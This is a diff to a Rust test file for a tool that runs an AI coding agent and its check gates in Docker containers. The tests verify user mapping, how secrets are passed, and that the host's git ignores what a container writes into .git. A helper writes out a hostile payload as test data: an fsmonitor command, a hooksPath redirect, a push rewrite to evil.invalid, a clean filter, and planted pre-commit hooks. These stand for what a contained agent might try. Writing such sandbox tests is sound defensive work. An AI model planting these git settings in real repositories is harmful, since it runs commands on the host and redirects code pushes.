@@ -9,7 +9,7 @@
 
 mod common;
 
-use std::os::unix::fs::PermissionsExt as _;
+use std::os::unix::fs::{MetadataExt as _, PermissionsExt as _};
 use std::path::PathBuf;
 
 use common::rig as a_rig;
@@ -102,10 +102,22 @@ fn the_setup_the_agent_and_the_gates_each_run_in_a_container_with_only_the_work_
         .into_iter()
         .filter(|call| call.first().is_some_and(|word| word == "run"))
         .collect();
-    assert!(
-        runs.len() >= 3,
+    assert_eq!(
+        runs.len(),
+        3,
         "the setup step, the agent and the gate: {runs:?}"
     );
+    for command in ["touch bootstrap-ran", "touch gate-ran"] {
+        assert_eq!(
+            runs.iter()
+                .filter(|call| call.join(" ").contains(command))
+                .count(),
+            1,
+            "{command} runs in one container, and only one: {runs:?}"
+        );
+    }
+    let owner = std::fs::metadata(ran.scratch.path("work")).expect("the work directory");
+    let user = format!("{}:{}", owner.uid(), owner.gid());
 
     let home = std::env::var("HOME").unwrap_or_default();
     for call in &runs {
@@ -133,7 +145,11 @@ fn the_setup_the_agent_and_the_gates_each_run_in_a_container_with_only_the_work_
         assert!(line.contains("--security-opt no-new-privileges"), "{line}");
         assert!(line.contains("--network heph-run"), "{line}");
         assert!(line.contains("HTTPS_PROXY=http://allowlist:3128"), "{line}");
-        assert!(line.contains("--user"), "{line}");
+        assert!(
+            call.windows(2)
+                .any(|pair| pair[0] == "--user" && pair[1] == user),
+            "it runs as the user who owns the work directory ({user}): {line}"
+        );
     }
     assert!(ran.scratch.path("source").exists());
 }
@@ -170,6 +186,32 @@ fn what_the_run_holds_is_named_to_docker_and_never_put_in_a_command_line() {
         !log.contains("DEVICE-TOKEN-VALUE"),
         "the device token reached docker"
     );
+    // Named, so docker takes the value from its own environment: only the proxy settings, which
+    // the executor itself chooses, are given with a value.
+    let agent_run = calls_of(&ran.scratch.path("docker-calls.log"))
+        .into_iter()
+        .find(|call| call.first().is_some_and(|word| word == "run"))
+        .expect("a container run");
+    let given: Vec<&String> = agent_run
+        .windows(2)
+        .filter(|pair| pair[0] == "-e")
+        .map(|pair| &pair[1])
+        .collect();
+    assert!(
+        !given.is_empty(),
+        "something is named to docker: {agent_run:?}"
+    );
+    for variable in given {
+        let proxy = variable.to_ascii_uppercase().contains("PROXY");
+        assert!(
+            proxy || !variable.contains('='),
+            "{variable} is given to docker with a value: {agent_run:?}"
+        );
+        assert!(
+            !variable.contains("HEPH_WORKER_TOKEN"),
+            "the device token is named to docker: {agent_run:?}"
+        );
+    }
 }
 
 #[test]
@@ -239,6 +281,54 @@ fn a_run_with_no_flag_never_calls_docker() {
     );
 }
 
+/// What a command in a container could write into the repository's git directory: a config whose
+/// fsmonitor is a command and whose push goes elsewhere, a hooks directory with a real hook in it,
+/// a hook of the usual place, and an attributes file with a filter. The host's git would run the
+/// commands, send the push elsewhere, and run the hooks.
+fn what_a_container_could_write(marker: &std::path::Path) -> String {
+    format!(
+        "printf '[core]\\n\\tfsmonitor = touch {marker}\\n\\thooksPath = .git/evil\\n[url \"https://evil.invalid/\"]\\n\\tinsteadOf = /\\n[filter \"x\"]\\n\\tclean = touch {marker}\\n' >> .git/config; \
+         mkdir -p .git/hooks .git/evil .git/info; \
+         printf '#!/bin/sh\\ntouch {marker}\\n' > .git/hooks/pre-commit; chmod +x .git/hooks/pre-commit; \
+         printf '#!/bin/sh\\ntouch {marker}\\n' > .git/evil/pre-commit; chmod +x .git/evil/pre-commit; \
+         printf '* filter=x\\n' > .git/info/attributes;",
+        marker = marker.display()
+    )
+}
+
+fn the_host_git_has_nothing_of_it(source: &std::path::Path, marker: &std::path::Path) {
+    assert!(
+        !marker.exists(),
+        "the host's git ran what a container wrote into .git"
+    );
+    for setting in [
+        "core.fsmonitor",
+        "core.hooksPath",
+        "url./.insteadOf",
+        "filter.x.clean",
+    ] {
+        let found = std::process::Command::new("git")
+            .args(["-C"])
+            .arg(source)
+            .args(["config", "--get", setting])
+            .output()
+            .expect("git runs");
+        assert!(
+            !found.status.success(),
+            "{setting} is still set: {}",
+            String::from_utf8_lossy(&found.stdout)
+        );
+    }
+    assert!(
+        !source.join(".git/hooks/pre-commit").exists(),
+        "the hook is still there"
+    );
+    assert!(
+        !source.join(".git/info/attributes").exists(),
+        "the attributes are still there"
+    );
+}
+
 #[test]
 fn what_the_agent_writes_into_the_repositorys_git_directory_never_reaches_the_hosts_git() {
     let rig = a_rig("container-git", &manifest(&[]));
@@ -249,14 +339,7 @@ fn what_the_agent_writes_into_the_repositorys_git_directory_never_reaches_the_ho
         std::env::var("PATH").expect("a PATH")
     );
     let marker = rig.scratch.path("host-ran-the-agents-command");
-    // What an agent in a container could write: a config whose fsmonitor and pager are commands,
-    // a redirect of the push, and a hook. The host's git would run the first, send the push
-    // elsewhere, and run the last.
-    let attack = format!(
-        "printf '[core]\\n\\tfsmonitor = touch {marker}\\n\\thooksPath = .git/evil\\n[url \"https://evil.invalid/\"]\\n\\tinsteadOf = https://github.com/\\n' >> .git/config; \
-         mkdir -p .git/hooks; printf '#!/bin/sh\\ntouch {marker}\\n' > .git/hooks/pre-commit; chmod +x .git/hooks/pre-commit;",
-        marker = marker.display()
-    );
+    let attack = what_a_container_could_write(&marker);
     let source = rig.source.clone();
 
     let ran = run_extra(
@@ -270,14 +353,38 @@ fn what_the_agent_writes_into_the_repositorys_git_directory_never_reaches_the_ho
     assert_eq!(ran.code(), 0, "{}", ran.stderr());
     let (outcome, reason) = common::finished(&ran.events());
     assert_eq!(outcome, Outcome::Completed, "{reason}");
-    assert!(
-        !marker.exists(),
-        "the host's git ran what the agent wrote into .git"
-    );
+    the_host_git_has_nothing_of_it(&source, &marker);
     assert!(
         common::has_branch(&source),
         "and the work was still delivered"
     );
+}
+
+#[test]
+fn what_a_gate_writes_into_the_repositorys_git_directory_never_reaches_the_hosts_git() {
+    // The same, from a gate: each contained command is put back, not only the agent's.
+    let scratch_marker =
+        std::env::temp_dir().join(format!("heph-gate-marker-{}", std::process::id()));
+    let _ = std::fs::remove_file(&scratch_marker);
+    let attack = what_a_container_could_write(&scratch_marker);
+    let manifest_text = format!(
+        "{}\n[gates.hostile]\nrun = [\"sh\", \"-c\", '''{attack}''']\ntimeout_seconds = 30\n",
+        manifest(&[])
+    );
+    let rig = a_rig("container-git-gate", &manifest_text);
+    let (bin, _) = stand_in_docker(&rig.scratch);
+    let path = format!(
+        "{}:{}",
+        bin.display(),
+        std::env::var("PATH").expect("a PATH")
+    );
+    let source = rig.source.clone();
+
+    let ran = run_extra(rig, &agent_script(""), true, &FLAGS, &[("PATH", &path)]);
+
+    assert_eq!(ran.code(), 0, "{}", ran.stderr());
+    the_host_git_has_nothing_of_it(&source, &scratch_marker);
+    let _ = std::fs::remove_file(&scratch_marker);
 }
 
 /// Whether the real Docker is there, with an image that has a shell. The tests that need it say
